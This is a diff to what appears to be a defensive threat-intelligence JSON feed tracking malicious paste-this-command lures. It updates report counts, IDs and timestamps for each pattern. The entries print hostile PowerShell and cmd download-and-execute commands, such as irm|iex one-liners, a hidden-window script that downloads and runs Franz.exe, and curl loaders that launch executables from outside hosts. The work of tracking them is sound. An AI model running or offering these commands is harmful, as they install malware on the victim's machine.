@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 89,
-    "ReportCount": 89,
+    "DistinctPayloadCount": 90,
+    "ReportCount": 90,
     "FirstSeen": "2026-11-25T16:19:24.484000+00:00",
-    "LastSeen": "2026-12-02T15:00:37.333000+00:00",
+    "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
       "cmwwbwpru0j9h0nmlgq3fci7c",
       "cmwwj0nvv000e0omlrzpsql9i",
@@ -94,12 +94,14 @@
       "cmx5vvesc0a720omlmz5ioatn",
       "cmx695fsj0ats0oml527ogzff",
       "cmx696byt0awm0omlf5vmiwhz",
-      "cmx696cys0awx0omlmpsn6em7"
+      "cmx696cys0awx0omlmpsn6em7",
+      "cmx69bmwg0b1n0omlgc5bu5ue"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
       "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
       "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
+      "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
       "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
       "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
@@ -741,11 +743,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 41,
-    "FirstSeen": "2026-11-25T15:15:42.220000+00:00",
+    "ReportCount": 40,
+    "FirstSeen": "2026-11-25T19:38:48.661000+00:00",
     "LastSeen": "2026-11-26T17:12:23.951000+00:00",
     "ReportIds": [
-      "cmww9msi40h9z0nmltnw91xnl",
       "cmwwj15ef001h0oml04xsg2rm",
       "cmwwjes1a005m0oml7y2oul78",
       "cmwwjf99d007i0oml80x5mdjm",
@@ -811,6 +812,23 @@
     ]
   },
   {
+    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 5,
+    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
+    "LastSeen": "2026-12-02T15:29:54.409000+00:00",
+    "ReportIds": [
+      "cmx5luhdq09vn0omlx41u0p3g",
+      "cmx5vvpw10a7s0omlyu7z2j38",
+      "cmx5yls7v0ali0omloadflcrb",
+      "cmx699vbc0ay90oml3g7qsnck",
+      "cmx6a80qj0be40omluvbnozja"
+    ],
+    "PayloadExamples": [
+      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
     "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 5,
@@ -841,21 +859,6 @@
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
-    ]
-  },
-  {
-    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 3,
-    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-02T10:04:41.133000+00:00",
-    "ReportIds": [
-      "cmx5luhdq09vn0omlx41u0p3g",
-      "cmx5vvpw10a7s0omlyu7z2j38",
-      "cmx5yls7v0ali0omloadflcrb"
-    ],
-    "PayloadExamples": [
-      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
